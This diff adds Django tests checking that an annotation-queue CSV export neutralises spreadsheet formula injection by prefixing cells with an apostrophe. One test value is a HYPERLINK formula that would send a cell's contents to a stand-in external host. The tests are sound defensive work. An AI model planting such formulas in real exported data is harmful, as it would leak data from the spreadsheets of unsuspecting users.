@@ -22,12 +22,18 @@ from django.utils import timezone
 from rest_framework import status
 from rest_framework.utils.encoders import JSONEncoder
 
-from model_hub.models.annotation_queues import AnnotationExportJob, QueueItem
+from model_hub.models.annotation_queues import (
+    AnnotationExportJob,
+    AnnotationQueueLabel,
+    QueueItem,
+)
 from model_hub.models.choices import (
     AnnotationExportJobStatus,
     QueueItemSourceType,
     QueueItemStatus,
 )
+from model_hub.models.develop_annotations import AnnotationsLabels
+from model_hub.models.score import Score
 from model_hub.serializers.annotation_queues import (
     QueueExportJobResponseSerializer,
     QueueExportScheduledResponseSerializer,
@@ -1003,3 +1009,118 @@ def test_null_workspace_queue_can_schedule_poll_and_download(
         assert dl_resp.status_code == status.HTTP_200_OK
         assert b"".join(dl_resp.streaming_content) == b'[{"ok":true}]'
         dl_resp.close()
+
+
+@pytest.mark.django_db(transaction=True)
+@override_settings(ANNOTATION_EXPORT_SYNC_MAX=50)
+def test_csv_export_sanitizes_leading_formula_characters(
+    auth_client, organization, workspace, user
+):
+    """Free-text cells starting with spreadsheet formula characters are prefixed
+    with an apostrophe in both sync and async CSV exports, while UUIDs stay raw."""
+    seed = _build_dataset_queue(
+        organization=organization, workspace=workspace, user=user, n_rows=1
+    )
+    queue = seed["queue"]
+    row = seed["rows"][0]
+    item = QueueItem.objects.get(queue=queue, dataset_row=row)
+    item.review_notes = "-cmd"
+    item.save(update_fields=["review_notes"])
+
+    original_name = user.name
+    user.name = "=Alice"
+    user.save(update_fields=["name"])
+
+    try:
+        label_name = "@label"
+        text_label = AnnotationsLabels.objects.create(
+            name=label_name,
+            type="text",
+            settings={},
+            organization=organization,
+            workspace=workspace,
+        )
+        AnnotationQueueLabel.objects.create(queue=queue, label=text_label, order=1)
+
+        text_value = '=HYPERLINK("https://example.test/?x="&R2,"Open")'
+        notes_value = "+SUM(1,1)"
+        Score.objects.create(
+            organization=organization,
+            workspace=workspace,
+            queue_item=item,
+            dataset_row=row,
+            source_type=QueueItemSourceType.DATASET_ROW.value,
+            label=text_label,
+            annotator=user,
+            score_source="human",
+            value={"text": text_value},
+            notes=notes_value,
+        )
+
+        resp = auth_client.get(
+            EXPORT_URL.format(queue_id=queue.id) + "?export_format=csv"
+        )
+        assert resp.status_code == status.HTTP_200_OK
+        sync_body = resp.content.decode("utf-8")
+
+        parsed = list(csv.reader(io.StringIO(sync_body)))
+        header = parsed[0]
+        data_row = parsed[1]
+        by_col = dict(zip(header, data_row, strict=True))
+
+        assert by_col["label_name"] == f"'{label_name}"
+        assert by_col["value"] == f"'{text_value}"
+        assert by_col["notes"] == f"'{notes_value}"
+        assert by_col["annotator_name"] == "'=Alice"
+        assert by_col["review_notes"] == "'-cmd"
+        assert by_col["source_id"] == str(row.id)
+        for cell in data_row:
+            assert not cell.startswith(("=", "+", "@"))
+
+        job = _make_job(queue, organization, workspace, user, "csv")
+        async_body, _count, _size = _render_text(job)
+        assert async_body == sync_body
+    finally:
+        user.name = original_name
+        user.save(update_fields=["name"])
+
+
+@pytest.mark.django_db(transaction=True)
+@override_settings(ANNOTATION_EXPORT_SYNC_MAX=50)
+def test_csv_export_keeps_numeric_scores_unescaped(
+    auth_client, organization, workspace, user
+):
+    """Negative numeric scores stay plain numbers without a leading apostrophe."""
+    seed = _build_dataset_queue(
+        organization=organization, workspace=workspace, user=user, n_rows=1
+    )
+    queue = seed["queue"]
+    row = seed["rows"][0]
+    item = QueueItem.objects.get(queue=queue, dataset_row=row)
+
+    numeric_label = AnnotationsLabels.objects.create(
+        name="score_num",
+        type="numeric",
+        settings={"min": 0, "max": 10, "step_size": 1, "display_type": "slider"},
+        organization=organization,
+        workspace=workspace,
+    )
+    AnnotationQueueLabel.objects.create(queue=queue, label=numeric_label, order=1)
+
+    Score.objects.create(
+        organization=organization,
+        workspace=workspace,
+        queue_item=item,
+        dataset_row=row,
+        source_type=QueueItemSourceType.DATASET_ROW.value,
+        label=numeric_label,
+        annotator=user,
+        score_source="human",
+        value={"value": -1},
+    )
+
+    resp = auth_client.get(EXPORT_URL.format(queue_id=queue.id) + "?export_format=csv")
+    assert resp.status_code == status.HTTP_200_OK
+    parsed = list(csv.reader(io.StringIO(resp.content.decode("utf-8"))))
+    by_col = dict(zip(parsed[0], parsed[1], strict=True))
+    assert by_col["value"] == "-1"
